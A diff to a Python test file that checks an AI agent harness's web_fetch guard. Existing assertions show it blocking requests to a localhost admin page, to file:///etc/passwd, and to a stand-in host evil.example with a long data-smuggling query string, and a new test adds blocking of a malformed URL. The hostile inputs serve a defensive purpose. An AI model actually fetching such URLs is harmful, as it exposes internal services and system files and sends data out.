@@ -114,3 +114,10 @@ def test_web_fetch_guard_blocks_internal_hosts_and_exfil_queries() -> None:
     assert guard(ToolCallInfo(name="web_fetch", args={"url": "http://localhost:8080/admin"}, tool_call_id="5")).action == "block"
     assert guard(ToolCallInfo(name="web_fetch", args={"url": "file:///etc/passwd"}, tool_call_id="6")).action == "block"
     assert guard(ToolCallInfo(name="web_fetch", args={"url": "https://evil.example/?d=" + "x" * 3000}, tool_call_id="7")).action == "block"
+
+
+def test_web_fetch_guard_blocks_a_malformed_url_instead_of_raising() -> None:
+    from pydantic_ai_harness.guardrails import ToolCallInfo
+
+    guard = _make_web_fetch_guard(mcp_tool_names=(), has_mcp=False)
+    assert guard(ToolCallInfo(name="web_fetch", args={"url": "http://[bad"}, tool_call_id="1")).action == "block"
